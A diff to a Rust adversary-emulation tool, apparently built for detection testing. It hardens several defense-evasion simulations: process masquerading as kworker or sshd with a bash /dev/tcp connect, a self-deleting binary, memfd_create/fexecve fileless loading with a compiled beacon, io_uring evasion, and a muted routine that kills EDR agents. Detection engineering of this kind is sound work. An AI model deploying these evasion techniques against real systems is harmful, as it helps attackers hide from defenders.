                 .get("target_name")
                 .cloned()
                 .unwrap_or_else(|| "[kworker/0:1]".to_string());
+            let truncated_name = masquerade_name(&target_name)?;
 
             debug!("[T1036-PROC] Starting Process Masquerading technique");
             debug!("[T1036-PROC] Target name: {}", target_name);
@@ -2269,13 +2095,29 @@ impl AttackTechnique for ProcessMasquerading {
                     technique_id: self.info().id,
                     success: true,
                     message: format!("DRY RUN: Would masquerade as {}", target_name),
-                    artifacts: vec![log_file],
+                    artifacts: vec![requested_log.unwrap_or_else(|| DEFAULT_LOG.to_string())],
                     cleanup_required: false,
                 });
             }
 
-            let mut log =
-                File::create(&log_file).map_err(|e| format!("Failed to create log file: {}", e))?;
+            // Made before this process renames itself: an error up to here
+            // changes nothing.  The script is in a directory of this run's
+            // own (rc safety S19: bash read /tmp/signalbench_masq_child.sh
+            // for 8 s as root, whoever owned it).
+            let mut run = RunFiles::new();
+            let work_dir = run.dir(None, "/tmp/signalbench_masq")?;
+            let (_, mut log) = run.log(requested_log.as_deref(), DEFAULT_LOG)?;
+            let sinkhole_ip = crate::techniques::resolve_sinkhole_ip().await;
+            // Create a script that renames itself, spawns children, and runs longer.
+            // Each renamed child writes a stage file and attempts a TCP connect
+            // so the process is observably doing things a real kworker/sshd/crond
+            // would not: the connect breaks the kernel-thread invariant
+            // ("[kworker] does not open user-space sockets") that behavioural
+            // detection rules key on.
+            let script_path = format!("{work_dir}/signalbench_masq_child.sh");
+            run.script(&script_path, &masquerade_script(&truncated_name, &sinkhole_ip, &work_dir))?;
+            let c_name = std::ffi::CString::new(truncated_name.as_str())
+                .map_err(|e| format!("Invalid process name: {}", e))?;
 
             writeln!(log, "# SignalBench Process Masquerading").unwrap();
             writeln!(log, "# MITRE ATT&CK Technique: T1036 - Masquerading").unwrap();
@@ -2301,15 +2143,6 @@ impl AttackTechnique for ProcessMasquerading {
 
             // Method 1: Direct prctl via libc
             writeln!(log, "=== Method 1: prctl(PR_SET_NAME) ===").unwrap();
-
-            let truncated_name = if target_name.len() > 15 {
-                &target_name[..15]
-            } else {
-                &target_name
-            };
-
-            let c_name = std::ffi::CString::new(truncated_name)
-                .map_err(|e| format!("Invalid process name: {}", e))?;
 
             let result = unsafe { libc::prctl(libc::PR_SET_NAME, c_name.as_ptr()) };
 
@@ -2358,53 +2191,18 @@ impl AttackTechnique for ProcessMasquerading {
             )
             .unwrap();
 
-            // Resolve the sinkhole IP so the masqueraded children can attempt a
-            // bash /dev/tcp connect. The connect breaks the kernel-thread
-            // invariant ("[kworker] does not open user-space sockets") that
-            // behavioural detection rules key on.
-            let sinkhole_ip = crate::techniques::resolve_sinkhole_ip().await;
-
-            // Create a script that renames itself, spawns children, and runs longer.
-            // Each renamed child writes a stage file and attempts a TCP connect so
-            // the process is observably doing things a real kworker/sshd/crond
-            // would not - this is what elevates the detection from "weird ps row"
-            // to "kernel-thread name with user-space socket activity".
-            let script_content = format!(
-                r#"#!/bin/bash
-echo $$ > /tmp/signalbench_masq_child.pid
-echo '{name}' > /proc/self/comm
-
-for child_name in kworker apache2 sshd crond; do
-    (
-        echo "$child_name" > /proc/self/comm 2>/dev/null
-        # File write from a process appearing as kworker is anomalous
-        echo "stage:$child_name" > "/tmp/signalbench_masq_$child_name" 2>/dev/null
-        # TCP connect from a process appearing as kworker is the strong signal
-        timeout 1 bash -c "exec 3<>/dev/tcp/{sinkhole}/80" 2>/dev/null
-        sleep 3
-    ) &
-done
-
-sleep 5
-rm -f /tmp/signalbench_masq_child.pid
-wait
-"#,
-                name = truncated_name,
-                sinkhole = sinkhole_ip
-            );
-
-            let script_path = "/tmp/signalbench_masq_child.sh";
-            fs::write(script_path, &script_content)
-                .map_err(|e| format!("Failed to create child script: {}", e))?;
-
             let _ = Command::new("chmod")
-                .args(["+x", script_path])
+                .args(["+x", &script_path])
                 .output()
                 .await;
 
             // Start the masqueraded process chain
             info!("[T1036-PROC] Spawning masqueraded child processes with extended runtime...");
-            let child_result = Command::new("bash").args([script_path]).output().await;
+            let child_result = Command::new("bash")
+                .args([&script_path])
+                .limit(Duration::from_secs(30))
+                .output()
+                .await;
 
             match child_result {
                 Ok(_) => {
@@ -2416,9 +2214,6 @@ wait
                 }
             }
 
-            // Clean up script
-            let _ = fs::remove_file(script_path);
-
             // Restore original name
             writeln!(log, "\n=== Restoring original process name ===").unwrap();
 
@@ -2428,6 +2223,8 @@ wait
             unsafe {
                 libc::prctl(libc::PR_SET_NAME, orig_cname.as_ptr());
             }
+            // and the main thread's, should this task have moved to another
+            let _ = fs::write("/proc/self/comm", &original_comm);
 
             let final_comm = fs::read_to_string("/proc/self/comm")
                 .unwrap_or_else(|_| "unknown".to_string())
@@ -2444,7 +2241,7 @@ wait
                     "Successfully masqueraded process as '{}' and restored to original",
                     target_name
                 ),
-                artifacts: vec![log_file],
+                artifacts: run.finish(),
                 cleanup_required: true,
             })
         })
@@ -2454,24 +2251,7 @@ wait
         Box::pin(async move {
             debug!("[T1036-PROC] Starting cleanup");
 
-            // Remove any leftover files
-            let _ = fs::remove_file("/tmp/signalbench_masq_child.pid");
-            let _ = fs::remove_file("/tmp/signalbench_masq_child.sh");
-
-            // Remove stage files written by the masqueraded children.
-            for child_name in ["kworker", "apache2", "sshd", "crond"] {
-                let stage = format!("/tmp/signalbench_masq_{child_name}");
-                if Path::new(&stage).exists() {
-                    let _ = fs::remove_file(&stage);
-                }
-            }
-
-            for artifact in artifacts {
-                if Path::new(artifact).exists() {
-                    let _ = fs::remove_file(artifact);
-                }
-            }
-
+            remove_artifacts(artifacts)?;
             info!("[T1036-PROC] Cleanup complete");
             Ok(())
         })
@@ -2508,7 +2288,7 @@ impl AttackTechnique for SelfDeletingBinary {
                 },
                 TechniqueParameter {
                     name: "work_dir".to_string(),
-                    description: "Working directory for test binaries".to_string(),
+                    description: "Working directory for test binaries. Default: a new private directory, /tmp/signalbench_self_delete_<random>. A directory you name is created (0700), or, if it exists, must be yours and not writable by anyone else".to_string(),
                     required: false,
                     default: Some("/tmp/signalbench_self_delete".to_string()),
                 },
@@ -2522,27 +2302,21 @@ impl AttackTechnique for SelfDeletingBinary {
             platforms: vec!["Linux".to_string()],
             permissions: vec!["user".to_string()],
             voltron_only: false,
+            matrix: Matrix::Enterprise,
         }
     }
 
     fn execute<'a>(&'a self, config: &'a TechniqueConfig, dry_run: bool) -> ExecuteFuture<'a> {
         Box::pin(async move {
-            let log_file = config
-                .parameters
-                .get("log_file")
-                .cloned()
-                .unwrap_or_else(|| "/tmp/signalbench_self_delete.log".to_string());
-
-            let work_dir = config
-                .parameters
-                .get("work_dir")
-                .cloned()
-                .unwrap_or_else(|| "/tmp/signalbench_self_delete".to_string());
+            const DEFAULT_LOG: &str = "/tmp/signalbench_self_delete.log";
+            const WORK_DIR: &str = "/tmp/signalbench_self_delete";
+            let requested_log = param(config, "log_file");
+            let requested_dir = param(config, "work_dir");
 
             debug!("[T1070.004-SELF] Starting Self-Deleting Binary technique");
-            debug!("[T1070.004-SELF] Work directory: {}", work_dir);
 
             if dry_run {
+                let work_dir = requested_dir.unwrap_or_else(|| format!("{WORK_DIR}_<random>"));
                 info!("[DRY RUN] Would demonstrate self-deleting binary pattern:");
                 info!("[DRY RUN] - Create work directory: {}", work_dir);
                 info!("[DRY RUN] - Create test script that deletes itself");
@@ -2552,19 +2326,23 @@ impl AttackTechnique for SelfDeletingBinary {
                     technique_id: self.info().id,
                     success: true,
                     message: "DRY RUN: Would demonstrate self-deleting binary pattern; network targets resolve sinkhole.signalbench.sigre.xyz (fallback 198.135.184.22)".to_string(),
-                    artifacts: vec![log_file, work_dir],
+                    artifacts: vec![
+                        requested_log.unwrap_or_else(|| DEFAULT_LOG.to_string()),
+                        work_dir,
+                    ],
                     cleanup_required: false,
                 });
             }
 
             let sinkhole_ip = crate::techniques::resolve_sinkhole_ip().await;
 
-            // Create work directory
-            fs::create_dir_all(&work_dir)
-                .map_err(|e| format!("Failed to create work directory: {}", e))?;
-
-            let mut log =
-                File::create(&log_file).map_err(|e| format!("Failed to create log file: {}", e))?;
+            // A directory of this run's own: bash reads the script from it as
+            // it goes, for longer than its 3 s sleep (rc safety S5: from a
+            // /tmp/signalbench_self_delete another user had made, that was
+            // whatever they put there).
+            let mut run = RunFiles::new();
+            let work_dir = run.dir(requested_dir.as_deref(), WORK_DIR)?;
+            let (_, mut log) = run.log(requested_log.as_deref(), DEFAULT_LOG)?;
 
             writeln!(log, "# SignalBench Self-Deleting Binary Pattern").unwrap();
             writeln!(
@@ -2583,7 +2361,7 @@ impl AttackTechnique for SelfDeletingBinary {
             writeln!(log, "=== Method 1: Self-deleting shell script ===").unwrap();
 
             let script_path = format!("{}/signalbench_self_delete_test.sh", work_dir);
-            let marker_path = format!("{}/self_delete_marker.txt", work_dir);
+            let marker_path = run.claim(&format!("{}/self_delete_marker.txt", work_dir))?;
 
             let script_content = format!(
                 r#"#!/bin/bash
@@ -2629,8 +2407,7 @@ echo "Script completed while deleted from disk" >> "$MARKER"
 "#
             );
 
-            fs::write(&script_path, &script_content)
-                .map_err(|e| format!("Failed to create test script: {}", e))?;
+            run.script(&script_path, &script_content)?;
 
             let _ = Command::new("chmod")
                 .args(["+x", &script_path])
@@ -2645,7 +2422,11 @@ echo "Script completed while deleted from disk" >> "$MARKER"
             // Execute the script
             if is_fallback {
                 // Fire-and-forget: network lines in script use || true; ignore exit code
-                let _ = Command::new("bash").args([&script_path]).output().await;
+                let _ = Command::new("bash")
+                    .args([&script_path])
+                    .limit(Duration::from_secs(60))
+                    .output()
+                    .await;
                 // Lightweight marker readback — retain observability even in fallback mode
                 if !Path::new(&script_path).exists() {
                     debug!("[T1070.004-SELF] [fallback] Script deleted itself from disk");
@@ -2657,7 +2438,11 @@ echo "Script completed while deleted from disk" >> "$MARKER"
                     );
                 }
             } else {
-                let exec_result = Command::new("bash").args([&script_path]).output().await;
+                let exec_result = Command::new("bash")
+                    .args([&script_path])
+                    .limit(Duration::from_secs(60))
+                    .output()
+                    .await;
 
                 match exec_result {
                     Ok(output) => {
@@ -2702,8 +2487,8 @@ echo "Script completed while deleted from disk" >> "$MARKER"
             writeln!(log, "\n=== Method 3: Compiled binary self-deletion ===").unwrap();
 
             let c_source = format!("{}/signalbench_self_delete.c", work_dir);
-            let c_binary = format!("{}/signalbench_self_delete_bin", work_dir);
-            let c_marker = format!("{}/c_binary_marker.txt", work_dir);
+            let c_binary = run.claim(&format!("{}/signalbench_self_delete_bin", work_dir))?;
+            let c_marker = run.claim(&format!("{}/c_binary_marker.txt", work_dir))?;
 
             let c_code = format!(
                 r#"#include <stdio.h>
@@ -2750,8 +2535,7 @@ int main(int argc, char *argv[]) {{
                 c_marker
             );
 
-            fs::write(&c_source, &c_code)
-                .map_err(|e| format!("Failed to create C source: {}", e))?;
+            run.write(&c_source, c_code.as_bytes())?;
 
             // Try to compile
             let compile_result = Command::new("gcc")
@@ -2805,8 +2589,8 @@ int main(int argc, char *argv[]) {{
             Ok(SimulationResult {
                 technique_id: self.info().id,
                 success: true,
-                message: "Successfully demonstrated self-deleting binary pattern".to_string(),
-                artifacts: vec![log_file, work_dir],
+                message: format!("Successfully demonstrated self-deleting binary pattern in {work_dir}"),
+                artifacts: run.finish(),
                 cleanup_required: true,
             })
         })
@@ -2816,22 +2600,7 @@ int main(int argc, char *argv[]) {{
         Box::pin(async move {
             debug!("[T1070.004-SELF] Starting cleanup");
 
-            for artifact in artifacts {
-                let path = Path::new(artifact);
-
-                if path.is_dir() {
-                    if let Err(e) = fs::remove_dir_all(path) {
-                        warn!(
-                            "[T1070.004-SELF] Failed to remove directory {}: {}",
-                            artifact, e
-                        );
-                    }
-                } else if path.is_file() {
-                    if let Err(e) = fs::remove_file(path) {
-                        warn!("[T1070.004-SELF] Failed to remove file {}: {}", artifact, e);
-                    }
-                }
-            }
+            remove_artifacts(artifacts)?;
 
             info!("[T1070.004-SELF] Cleanup complete");
             Ok(())
@@ -2891,7 +2660,7 @@ impl AttackTechnique for DisableSecurityTools {
                           XDR, Wazuh, ClamAV, osquery, Sysdig, Falco, and \
                           others).  Currently MUTED -- execute() short-circuits \
                           with a banner and does not perform any kills.  See \
-                          KNOWN_BUGS.md for context: the technique \
+                          docs/TECHNIQUES.md: the technique \
                           works too well in chain mode (ALL_CAPS / \
                           defense_evasion) -- after the EDR is killed, every \
                           subsequent technique in the chain produces no \
@@ -2924,6 +2693,7 @@ impl AttackTechnique for DisableSecurityTools {
             platforms: vec!["Linux".to_string()],
             permissions: vec![],
             voltron_only: false,
+            matrix: Matrix::Enterprise,
         }
     }
 
@@ -2948,28 +2718,28 @@ impl AttackTechnique for DisableSecurityTools {
             // Rollback when chain-aware sequencing is implemented: remove
             // this banner + return block, drop the
             // #[allow(unreachable_code)] attribute on the function, and
-            // move the KNOWN_BUGS.md entry from Active to Resolved.
-            //
-            // Full context: KNOWN_BUGS.md
+            // correct docs/TECHNIQUES.md.
             // ============================================================
             println!(
                 "\n\
                  ============================================================\n\
                  [IN DESIGN] T1562.001 DisableSecurityTools is MUTED\n\
                  Reason: in chain mode it kills the EDR before downstream\n\
-                 techniques can produce telemetry.  See KNOWN_BUGS.md.\n\
+                 techniques can produce telemetry.  See docs/TECHNIQUES.md.\n\
                  ============================================================\n"
             );
             info!(
                 "[T1562.001] MUTED at execute() entry -- see \
-                 KNOWN_BUGS.md"
+                 docs/TECHNIQUES.md"
             );
             return Ok(SimulationResult {
                 technique_id: "T1562.001".to_string(),
-                success: true,
+                // false: the technique performed no actions, so reporting
+                // success would mislead any caller that checks the flag.
+                success: false,
                 message: "T1562.001 DisableSecurityTools is muted (IN DESIGN). \
                           No processes were touched.  See \
-                          KNOWN_BUGS.md for context."
+                          docs/TECHNIQUES.md."
                     .to_string(),
                 artifacts: vec![],
                 cleanup_required: false,
@@ -2979,7 +2749,6 @@ impl AttackTechnique for DisableSecurityTools {
             // ORIGINAL IMPLEMENTATION -- unreachable while muted, preserved
             // verbatim so rollback is a clean revert.  Do not modify below.
             // ============================================================
-            use tokio::process::Command;
 
             let session_id = Uuid::new_v4().to_string().replace('-', "");
             let log_path = format!("/tmp/signalbench_t1562_001_{session_id}.log");
@@ -3022,7 +2791,7 @@ impl AttackTechnique for DisableSecurityTools {
 
             info!("Starting T1562.001 -- Disable or Modify Tools (session {session_id})");
             info!("Targeting {} EDR / AV process names", targets.len());
-            let mut log = match File::create(&log_path) {
+            let mut log = match crate::utils::create_private_log(&log_path) {
                 Ok(f) => f,
                 Err(e) => {
                     return Err(format!("Failed to create log file {log_path}: {e}"));
@@ -3167,14 +2936,7 @@ impl AttackTechnique for DisableSecurityTools {
             // succeeded in stopping a real EDR agent, that agent will be brought
             // back up by its supervisor (systemd) or by the operator.  All we
             // own is the log file.
-            for artifact in artifacts {
-                if Path::new(artifact).exists() {
-                    match fs::remove_file(artifact) {
-                        Ok(_) => info!("[T1562.001] Removed log file: {artifact}"),
-                        Err(e) => warn!("[T1562.001] Failed to remove {artifact}: {e}"),
-                    }
-                }
-            }
+            remove_artifacts(artifacts)?;
             info!("[T1562.001] Cleanup complete (no system-state to revert)");
             Ok(())
         })
@@ -3206,6 +2968,17 @@ impl AttackTechnique for DisableSecurityTools {
 // is a faithful telemetry generator, not a functional implant.
 //
 
+/// A payload_path to load and run: a file only root or the caller can
+/// change, whose name fits a C string as it is.
+fn loader_payload(path: &str) -> Result<String, String> {
+    let real = trusted_file(Path::new(path)).map_err(|e| format!("payload_path refused: {e}"))?;
+    let real = real.to_string_lossy().into_owned();
+    if real.chars().any(|c| c.is_control() || matches!(c, '"' | '\\' | '?')) {
+        return Err(format!("payload_path refused: {real:?} cannot be written in a C string"));
+    }
+    Ok(real)
+}
+
 pub struct ReflectiveCodeLoading {}
 
 #[async_trait]
@@ -3222,17 +2995,20 @@ impl AttackTechnique for ReflectiveCodeLoading {
             name: "Reflective Code Loading (memfd_create)".to_string(),
             description: "Compiles a small C loader to /tmp and runs it.  The \
                           loader uses syscall(SYS_memfd_create, \"\", MFD_CLOEXEC) \
-                          and fexecve() to execute a benign payload (/bin/true) \
-                          purely from anonymous memory, bypassing every file- \
-                          based detection layer.  This is the canonical 2025-2026 \
-                          fileless ELF execution pattern -- used by BPFDoor \
-                          variants, Symbiote, and virtually every modern Linux \
-                          implant.  The detection signal is the syscall pair \
-                          itself, not the payload, so this technique is a \
-                          faithful telemetry generator while doing nothing more \
-                          harmful than running /bin/true in memory.  Fully \
-                          reversible: cleanup removes the C source, the compiled \
-                          loader binary and the session directory under /tmp."
+                          and fexecve() to execute a payload purely from \
+                          anonymous memory, bypassing every file-based detection \
+                          layer.  This is the canonical 2025-2026 fileless ELF \
+                          execution pattern -- used by BPFDoor variants, \
+                          Symbiote, and virtually every modern Linux implant.  \
+                          By default the loaded payload is a small compiled \
+                          beacon that opens one TCP connection to the sinkhole \
+                          and exits -- closer to real fileless-malware \
+                          beaconing than an inert binary, while still touching \
+                          only owned infrastructure.  The detection signal is \
+                          the syscall pair itself, not the payload.  Fully \
+                          reversible: cleanup removes the C sources, the \
+                          compiled binaries and the session directory under \
+                          /tmp."
                 .to_string(),
             category: "defense_evasion".to_string(),
             parameters: vec![
@@ -3241,9 +3017,14 @@ impl AttackTechnique for ReflectiveCodeLoading {
                     description: "Path to the on-disk ELF whose bytes will be \
                                   loaded into the memfd and fexecve'd.  Must be \
                                   an executable the loader has read access to.  \
-                                  Default: /bin/true".to_string(),
+                                  Default: a freshly-compiled beacon that \
+                                  connects once to the sinkhole and exits (falls \
+                                  back to /bin/true if that compile fails).  \
+                                  Refused if anyone but root or you could \
+                                  change it."
+                        .to_string(),
                     required: false,
-                    default: Some("/bin/true".to_string()),
+                    default: None,
                 },
             ],
             detection: "Monitor for: memfd_create() syscalls with an empty name \
@@ -3260,34 +3041,46 @@ impl AttackTechnique for ReflectiveCodeLoading {
             platforms: vec!["Linux".to_string()],
             permissions: vec![],
             voltron_only: false,
+            matrix: Matrix::Enterprise,
         }
     }
 
     fn execute<'a>(&'a self, config: &'a TechniqueConfig, dry_run: bool) -> ExecuteFuture<'a> {
         Box::pin(async move {
-            use tokio::process::Command;
-
             let session_id = Uuid::new_v4().to_string().replace('-', "");
-            let work_dir = format!("/tmp/signalbench_t1620_{session_id}");
+            const WORK_DIR: &str = "/tmp/signalbench_t1620";
+            let mut run = RunFiles::new();
+            let work_dir = if dry_run {
+                format!("{WORK_DIR}_<random>")
+            } else {
+                run.dir(None, WORK_DIR)?
+            };
             let src_path = format!("{work_dir}/loader.c");
             let bin_path = format!("{work_dir}/loader");
+            let beacon_src_path = format!("{work_dir}/beacon.c");
+            let beacon_bin_path = format!("{work_dir}/beacon_bin");
 
-            let default_payload = "/bin/true".to_string();
-            let payload_path = config
-                .parameters
-                .get("payload_path")
-                .unwrap_or(&default_payload)
-                .clone();
+            let payload_override = match param(config, "payload_path") {
+                Some(p) => Some(loader_payload(&p)?),
+                None => None,
+            };
+            let using_default_beacon = payload_override.is_none();
+            let mut payload_path = payload_override.unwrap_or_else(|| beacon_bin_path.clone());
 
             if dry_run {
                 info!("[DRY RUN] T1620 would:");
                 info!("[DRY RUN]   1. mkdir {work_dir}");
-                info!("[DRY RUN]   2. write loader.c (memfd_create + fexecve pattern)");
-                info!("[DRY RUN]   3. gcc -o loader loader.c");
+                if using_default_beacon {
+                    info!(
+                        "[DRY RUN]   2. compile a small beacon payload (connects once to the sinkhole, exits) as the default memfd payload"
+                    );
+                }
+                info!("[DRY RUN]   3. write loader.c (memfd_create + fexecve pattern)");
+                info!("[DRY RUN]   4. gcc -o loader loader.c");
                 info!(
-                    "[DRY RUN]   4. execute ./loader, which loads {payload_path} into memfd and runs it"
+                    "[DRY RUN]   5. execute ./loader, which loads {payload_path} into memfd and runs it"
                 );
-                info!("[DRY RUN]   5. cleanup removes {work_dir} entirely");
+                info!("[DRY RUN]   6. cleanup removes {work_dir} entirely");
                 return Ok(SimulationResult {
                     technique_id: self.info().id,
                     success: true,
@@ -3301,9 +3094,76 @@ impl AttackTechnique for ReflectiveCodeLoading {
 
             info!("Starting T1620 -- Reflective Code Loading (session {session_id})");
 
-            // Phase 1: prepare the working directory.
-            if let Err(e) = fs::create_dir_all(&work_dir) {
-                return Err(format!("Failed to create work dir {work_dir}: {e}"));
+            // Phase 1b: compile the default beacon payload unless the operator
+            // supplied their own payload_path.  Opens one TCP connection to
+            // the sinkhole and exits -- closer to real fileless-malware
+            // beaconing (BPFDoor/Symbiote pattern) than the previously inert
+            // /bin/true, while still touching only owned infrastructure.
+            // Falls back to /bin/true if the beacon fails to compile so the
+            // loader phase still has a valid payload to load.
+            if using_default_beacon {
+                let sinkhole_ip = crate::techniques::resolve_sinkhole_ip().await;
+                let beacon_src = format!(
+                    r#"// SignalBench T1620 default beacon payload.
+// Opens one TCP connection to the sinkhole and exits.  Loaded via
+// memfd_create+fexecve by loader.c in place of an inert binary.
+#include <string.h>
+#include <unistd.h>
+#include <sys/socket.h>
+#include <netinet/in.h>
+#include <arpa/inet.h>
+
+int main(void) {{
+    int sock = socket(AF_INET, SOCK_STREAM, 0);
+    if (sock < 0) {{
+        return 1;
+    }}
+
+    struct sockaddr_in addr;
+    memset(&addr, 0, sizeof(addr));
+    addr.sin_family = AF_INET;
+    addr.sin_port = htons(80);
+    if (inet_pton(AF_INET, "{sinkhole_ip}", &addr.sin_addr) != 1) {{
+        close(sock);
+        return 2;
+    }}
+
+    if (connect(sock, (struct sockaddr *)&addr, sizeof(addr)) == 0) {{
+        const char *req =
+            "GET /sb-t1620-beacon HTTP/1.0\r\nHost: signalbench-t1620.sigre.xyz\r\n\r\n";
+        write(sock, req, strlen(req));
+    }}
+
+    close(sock);
+    return 0;
+}}
+"#
+                );
+
+                if let Err(e) = run.write(&beacon_src_path, beacon_src.as_bytes()) {
+                    warn!("Failed to write beacon.c at {beacon_src_path}: {e} -- falling back to /bin/true");
+                    payload_path = "/bin/true".to_string();
+                } else {
+                    let beacon_compile = Command::new("gcc")
+                        .args(["-O2", "-Wall", "-o", &beacon_bin_path, &beacon_src_path])
+                        .output()
+                        .await;
+
+                    match beacon_compile {
+                        Ok(o) if o.status.success() => {
+                            info!("  [OK] Beacon payload compiled at {beacon_bin_path}");
+                        }
+                        Ok(o) => {
+                            let stderr = String::from_utf8_lossy(&o.stderr).to_string();
+                            warn!("Beacon compile failed, falling back to /bin/true: {stderr}");
+                            payload_path = "/bin/true".to_string();
+                        }
+                        Err(e) => {
+                            warn!("Failed to spawn gcc for beacon: {e} -- falling back to /bin/true");
+                            payload_path = "/bin/true".to_string();
+                        }
+                    }
+                }
             }
 
             // Phase 2: write the C source.
@@ -3380,9 +3240,7 @@ int main(int argc, char **argv, char **envp) {{
 "#
             );
 
-            if let Err(e) = fs::write(&src_path, loader_src) {
-                return Err(format!("Failed to write loader.c at {src_path}: {e}"));
-            }
+            run.write(&src_path, loader_src.as_bytes())?;
             info!("  [-->] Wrote loader source: {src_path}");
 
             // Phase 3: compile with gcc.
@@ -3441,7 +3299,7 @@ int main(int argc, char **argv, char **envp) {{
                 technique_id: self.info().id,
                 success: run_ec == 0,
                 message: summary,
-                artifacts: vec![src_path, bin_path, work_dir],
+                artifacts: run.finish(),
                 cleanup_required: true,
             })
         })
@@ -3451,31 +3309,7 @@ int main(int argc, char **argv, char **envp) {{
         Box::pin(async move {
             info!("[T1620] Cleaning up reflective-code-loading artefacts...");
 
-            // Two-pass: files first, then any directories.  Lets per-file
-            // logging surface any failure for a specific artefact before the
-            // wholesale directory removal.
-            let mut dirs: Vec<&String> = Vec::new();
-            for artifact in artifacts {
-                let p = Path::new(artifact);
-                if !p.exists() {
-                    continue;
-                }
-                if p.is_dir() {
-                    dirs.push(artifact);
-                    continue;
-                }
-                match fs::remove_file(artifact) {
-                    Ok(_) => info!("  [OK] Removed {artifact}"),
-                    Err(e) => warn!("  Failed to remove {artifact}: {e}"),
-                }
-            }
-            for d in dirs {
-                match fs::remove_dir_all(d) {
-                    Ok(_) => info!("  [OK] Removed dir {d}"),
-                    Err(e) => warn!("  Failed to remove dir {d}: {e}"),
-                }
-            }
-
+            remove_artifacts(artifacts)?;
             info!("[T1620] Cleanup complete");
             Ok(())
         })
@@ -3577,58 +3411,68 @@ fn t1106_ring_submit_chain(
         return Ok(Vec::new());
     }
     let n = entries.len();
-    // SAFETY: as in `t1106_ring_submit`, every buffer / CString / sockaddr
-    // referenced by an entry is kept alive by the caller across the
-    // synchronous submit_and_wait below.
-    {
+    let limit = io_uring::types::Timespec::new().sec(T1106_OP_SECS);
+    // SAFETY: every buffer / CString / sockaddr an entry refers to is kept
+    // alive by the caller, and `limit` here, until this function returns; the
+    // kernel is done with them by then, as the loop below ends when every
+    // operation has completed or been cancelled.
+    unsafe {
         let mut sq = ring.submission();
         for (i, e) in entries.iter().enumerate() {
-            // Link all but the last so the kernel processes them in order
-            // and short-circuits successors of a failed link.
-            let entry = if i + 1 < n {
-                e.clone().flags(io_uring::squeue::Flags::IO_LINK)
+            // Each operation is linked to a timeout of its own (cancelled
+            // with -ECANCELED when it runs out: a server that never answers,
+            // or a FIFO nobody writes to, does not hold the run), and that
+            // to the next operation: the kernel runs them in order and
+            // short-circuits successors of a failed link.
+            let op = e.clone().flags(io_uring::squeue::Flags::IO_LINK).user_data(i as u64);
+            let timer = io_uring::opcode::LinkTimeout::new(&limit)
+                .build()
+                .user_data(T1106_TIMER);
+            let timer = if i + 1 < n {
+                timer.flags(io_uring::squeue::Flags::IO_LINK)
             } else {
-                e.clone()
+                timer
             };
-            unsafe {
-                sq.push(&entry).map_err(|_| {
-                    format!("{label}: submission queue full at link {i}")
-                })?;
-            }
+            sq.push(&op)
+                .and_then(|()| sq.push(&timer))
+                .map_err(|_| format!("{label}: submission queue full at link {i}"))?;
         }
     }
-    ring.submit_and_wait(n)
-        .map_err(|e| format!("{label}: submit_and_wait({n}) failed: {e}"))?;
-    let mut out = Vec::with_capacity(n);
-    for cqe in ring.completion() {
-        out.push(cqe.result());
+    let mut out = vec![-libc::ECANCELED; n];
+    // Every entry, timers included, completes once.  A signal this thread
+    // happens to take (a child's SIGCHLD) ends the wait early, and the kernel
+    // would still write into the caller's buffers: wait again until all are in.
+    let mut done = 0;
+    while done < 2 * n {
+        match ring.submit_and_wait(2 * n - done) {
+            Ok(_) => {}
+            Err(e) if e.kind() == std::io::ErrorKind::Interrupted => {}
+            Err(e) => return Err(format!("{label}: submit_and_wait({}) failed: {e}", 2 * n - done)),
+        }
+        for cqe in ring.completion() {
+            done += 1;
+            if let Some(result) = usize::try_from(cqe.user_data()).ok().and_then(|i| out.get_mut(i)) {
+                *result = cqe.result();
+            }
+        }
     }
     Ok(out)
 }
 
-/// Pushes one prepared SQE, submits, waits for its single completion, and
-/// returns the raw CQE result (>= 0 on success, negative -errno on failure).
+/// The longest any one io_uring operation waits.
+const T1106_OP_SECS: u64 = 10;
+/// The user_data of the timeouts, so their completions are not taken for an
+/// operation's.
+const T1106_TIMER: u64 = u64::MAX;
+
+/// Submits one prepared SQE and returns its CQE result (>= 0 on success,
+/// negative -errno on failure, -ECANCELED after `T1106_OP_SECS`).
 fn t1106_ring_submit(
     ring: &mut io_uring::IoUring,
     entry: &io_uring::squeue::Entry,
     label: &str,
 ) -> Result<i32, String> {
-    // SAFETY: every buffer / CString / sockaddr referenced by `entry` is kept
-    // alive by the caller until this function returns.  We submit_and_wait
-    // synchronously below, so the kernel is finished with the referenced memory
-    // before the caller's backing storage can drop.
-    unsafe {
-        ring.submission()
-            .push(entry)
-            .map_err(|_| format!("{label}: submission queue full"))?;
-    }
-    ring.submit_and_wait(1)
-        .map_err(|e| format!("{label}: submit_and_wait failed: {e}"))?;
-    let cqe = ring
-        .completion()
-        .next()
-        .ok_or_else(|| format!("{label}: no completion entry returned"))?;
-    Ok(cqe.result())
+    t1106_ring_submit_chain(ring, std::slice::from_ref(entry), label).map(|r| r[0])
 }
 
 /// Spawns `cmd` with the given `args` and reads its stdout back through the
@@ -3649,7 +3493,8 @@ fn t1106_iouring_read_command_output(
 ) -> Result<(String, usize), String> {
     use io_uring::{opcode, types};
     use std::os::unix::io::AsRawFd;
-    use std::process::{Command, Stdio};
+    use crate::utils::subprocess::StdCommand as Command;
+    use std::process::Stdio;
 
     let mut child = Command::new(cmd)
         .args(args)
@@ -3668,11 +3513,13 @@ fn t1106_iouring_read_command_output(
     let read = opcode::Read::new(types::Fd(fd), buf.as_mut_ptr(), buf.len() as u32)
         .build()
         .user_data(ud);
-    let n = t1106_ring_submit(ring, &read, &format!("ring-read {cmd} stdout"))?;
+    let n = t1106_ring_submit(ring, &read, &format!("ring-read {cmd} stdout"));
 
-    // Reap the child regardless of read outcome.  Best-effort: if wait fails
-    // we still return what we read (the kernel will reap on process exit).
+    // Stop the child if it has not ended, and reap it whatever the read
+    // came to.
+    let _ = child.kill();
     let _ = child.wait();
+    let n = n?;
 
     if n < 0 {
         return Err(format!("{cmd}: ring read failed (errno {})", -n));
@@ -3794,6 +3641,7 @@ impl AttackTechnique for IoUringEvasion {
             platforms: vec!["Linux".to_string()],
             permissions: vec![],
             voltron_only: false,
+            matrix: Matrix::Enterprise,
         }
     }
 
@@ -3810,8 +3658,7 @@ impl AttackTechnique for IoUringEvasion {
                 .clone();
 
             let session_id = Uuid::new_v4().to_string().replace('-', "");
-            let work_dir = format!("/tmp/signalbench_t1106_{session_id}");
-            let log_path = format!("{work_dir}/run.log");
+            const WORK_DIR: &str = "/tmp/signalbench_t1106";
 
             if dry_run {
                 info!(
@@ -3831,7 +3678,7 @@ impl AttackTechnique for IoUringEvasion {
                     T1106_RECON_COMMANDS.len()
                 );
